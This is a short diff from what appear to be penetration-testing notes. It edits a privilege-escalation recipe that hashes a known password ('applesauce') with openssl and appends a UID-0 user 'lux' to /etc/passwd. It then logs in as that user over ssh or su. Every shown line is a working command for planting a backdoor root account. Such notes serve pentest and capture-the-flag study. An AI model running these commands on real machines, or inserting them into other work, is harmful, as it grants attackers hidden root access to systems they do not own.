@@ -50,5 +50,5 @@ HASH=$(openssl passwd -1 -salt xyz 'applesauce')
 tail -c1 /etc/passwd | od -c
 echo 'lux:$HASH:0:0:lux:/root:/bin/sh' >> /etc/passwd
 tail -1 /etc/passwd
-ssh lux@<targetip> / su lux #When prompted
+ssh lux@<targetip> / su lux #When prompted, use applesauce as pw
 ```
